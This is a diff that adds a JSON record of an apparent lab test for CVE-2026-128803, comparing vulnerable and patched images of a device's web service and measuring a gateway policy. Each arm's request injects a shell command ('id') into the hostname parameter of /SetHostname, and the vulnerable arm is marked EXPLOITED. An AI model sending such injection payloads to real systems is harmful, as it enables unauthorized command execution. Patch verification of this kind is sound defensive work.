@@ -1,0 +1,51 @@
+{
+  "app_sha256": "94b7810bcc7529356e6b7a7b5765fdef41cda0b9ad0576b6470566cfecb06d15",
+  "arms": {
+    "patched": {
+      "bytes": 149,
+      "host": "ff-apache02",
+      "image": "localhost/ff-icpdas-128803-patched:16.0.3.0-patched",
+      "matched": 22,
+      "mismatches": [],
+      "port": 8208,
+      "request": "GET /SetHostname?hostname=u7526m%3Bid",
+      "rows": 22,
+      "sha256": "1f53ef6294f8e89621de502c0466710300e28d0d4547a2849afa093f3f03709a",
+      "status": 200
+    },
+    "vuln": {
+      "bytes": 275,
+      "host": "ff-apache02",
+      "image": "localhost/ff-icpdas-128803-vuln:16.0.0.0-vuln",
+      "matched": 22,
+      "mismatches": [],
+      "port": 8207,
+      "request": "GET /SetHostname?hostname=u7526m%3Bid",
+      "rows": 22,
+      "sha256": "a2bcafa7476e5f36e212e79ca357f5594e21b9dcc34434064bd263ce072191d6",
+      "status": 200
+    }
+  },
+  "entry_sha256": "229b55ec3cfad7f721cacab16d78f1422d302f5d10baf104da167f353142a712",
+  "gateway_ab": {
+    "backend": "http://10.20.0.226:8207",
+    "claims_with": 19,
+    "claims_without": 4,
+    "generated_by": "lab/icpdas-128803/gw-ab.py",
+    "inline_with": 20,
+    "inline_without": 4,
+    "port_with": 8914,
+    "port_without": 8915,
+    "probes": 25,
+    "with_policy_sha256": "93ad44c6b9ade56dc7c2c79ee4b63e1db68e2ecdd7135d0ee4228a3e43ae62c1",
+    "without_policy_sha256": "b368d332e64eacc2e104b529725ffc26bec223697b5faac32e027af5597c999b"
+  },
+  "measured_at": "2027-01-02T03:21:30Z",
+  "run": "data/lab/poc-runs/CVE-2026-128803-20270102T032130Z",
+  "stamp": "20270102T032130Z",
+  "store_sha256": "52811873d12bf174f103b7770f956895af3061d52dfc18d787f4a970adcb7e37",
+  "verdicts": {
+    "patched": "NOT-VULNERABLE",
+    "vuln": "EXPLOITED"
+  }
+}
